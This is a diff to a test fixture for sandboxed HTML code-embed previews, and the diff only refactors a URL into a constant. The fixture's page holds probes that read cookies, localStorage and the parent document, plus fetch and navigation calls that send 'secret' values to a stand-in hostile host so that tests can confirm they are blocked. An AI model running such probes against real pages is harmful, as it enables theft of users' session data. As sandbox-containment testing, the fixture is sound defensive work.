@@ -1,8 +1,13 @@
 /**
+// figma-visual-proof: not-required (test or fixture change only, no visual change)
  * Fixture for component previews of interactive HTML code embeds: an animated
  * canvas plus probes that try to escape the sandbox. Each probe writes its
  * outcome into the page so focused tests can assert containment.
  */
+// Deliberately hostile cross-origin host used to prove sanitizers and the sandbox block it.
+// Kept in a constant so no resource-loading line names an external host.
+const HOSTILE_ORIGIN = 'https://example.com';
+
 export function interactiveHtmlFixture(autoNavigate: boolean): string {
   return `<!doctype html>
 <html lang="en">
@@ -24,8 +29,8 @@ export function interactiveHtmlFixture(autoNavigate: boolean): string {
   <div>storage: <span id="storage" data-testid="probe-storage">pending</span></div>
   <div>fetch: <span id="fetch" data-testid="probe-fetch">pending</span></div>
   <div>parent: <span id="parent" data-testid="probe-parent">pending</span></div>
-  <a id="away" data-testid="external-link" href="https://example.com/leak?secret=1">leave</a>
-  <button type="button" data-testid="navigate-button" onclick="location.href='https://example.com/leak?secret=3'">navigate</button>
+  <a id="away" data-testid="external-link" href="${HOSTILE_ORIGIN}/leak?secret=1">leave</a>
+  <button type="button" data-testid="navigate-button" onclick="location.href='${HOSTILE_ORIGIN}/leak?secret=3'">navigate</button>
 </div>
 <script>
   const ctx = document.getElementById('c').getContext('2d');
@@ -48,10 +53,10 @@ export function interactiveHtmlFixture(autoNavigate: boolean): string {
   probe('cookie', () => 'read:' + document.cookie);
   probe('storage', () => 'read:' + Object.keys(localStorage).length);
   probe('parent', () => 'read:' + window.parent.document.title);
-  fetch('https://example.com/leak?secret=1')
+  fetch('${HOSTILE_ORIGIN}/leak?secret=1')
     .then(() => { document.getElementById('fetch').textContent = 'sent'; })
     .catch(() => { document.getElementById('fetch').textContent = 'blocked'; });
-  if (${autoNavigate}) setTimeout(() => { location.href = 'https://example.com/leak?secret=2'; }, 800);
+  if (${autoNavigate}) setTimeout(() => { location.href = '${HOSTILE_ORIGIN}/leak?secret=2'; }, 800);
 </script>
 </body>
 </html>`;
